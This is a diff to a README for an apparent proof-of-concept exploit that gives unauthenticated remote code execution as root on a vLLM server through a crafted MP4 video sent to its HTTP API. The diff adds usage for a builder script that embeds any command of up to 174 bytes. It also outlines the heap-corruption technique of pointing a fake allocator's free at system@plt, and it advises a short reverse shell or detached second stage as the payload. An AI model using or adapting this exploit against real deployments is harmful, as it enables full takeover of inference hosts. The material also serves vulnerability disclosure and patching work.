@@ -1,8 +1,9 @@
-# vLLM MOV tenc/senc media RCE — minimal repro
+# vLLM MOV tenc/senc media RCE - Minimal reproduction
 
 Target: `vllm/vllm-openai-cpu:latest` (vLLM 0.34.0, amd64; FFmpeg 8.1.x via the
-OpenCV wheel; static non-PIE CPython). Attack surface: the unauthenticated HTTP API
-only (TCP 8000). No UDP, no RTP, no co-location, no injection.
+OpenCV wheel; static non-PIE CPython).
+
+Unauthenticated. Requires a model capable of video input.
 
 ## Run
 
@@ -15,7 +16,7 @@ until curl -sf http://127.0.0.1:8000/v1/models >/dev/null; do sleep 5; done
 python3 send.py <target-ip> 8000 Qwen/Qwen2.5-VL-3B-Instruct drain.mp4
 
 # on the target host: read the marker from the stopped container
-docker cp zerodaycloud-vllm:/tmp/pwned_s2 -
+docker cp vllm:/tmp/pwned_s2 -
 # -> uid=0(root) gid=0(root) groups=0(root)
 ```
 
@@ -34,6 +35,23 @@ worker pool, or the exploit path and can be dropped on a GPU / smaller model.
 - The process aborts after the command; use a detached second stage for a real
   payload.
 
+## Generating the MP4 with an arbitrary command
+
+```bash
+python3 build.py --cmd 'id>/tmp/pwned_s2' --out drain.mp4     # reproduces the shipped file
+python3 build.py --cmd 'touch /tmp/pwned' --out /tmp/p.mp4    # any command, <=174 bytes
+```
+
+`build.py` constructs the fragmented MP4: the benign class-64 drain fragment, the
+`tenc(16)`/`tenc(255)`, and the 4-sample `senc` that stages the two fixed-address
+landings and plants the fake allocator block at `A0 = _PyRuntime.mem.ctx`
+(`obj.free = system@plt`, `obj.ctx = A0+0x50` where the command lives).
+
+Options: `--cmd TEXT`, `--out PATH`, `--drain N` (default 2000 drain samples),
+`--x1/--w1/--a0` (fixed image addresses; defaults are for the amd64 CPU image).
+
+The command runs as root, so it must fit in the 174 bytes after `A0+0x50`; use a
+short reverse shell or a detached second stage.
 
 ## Process of Discovery
 
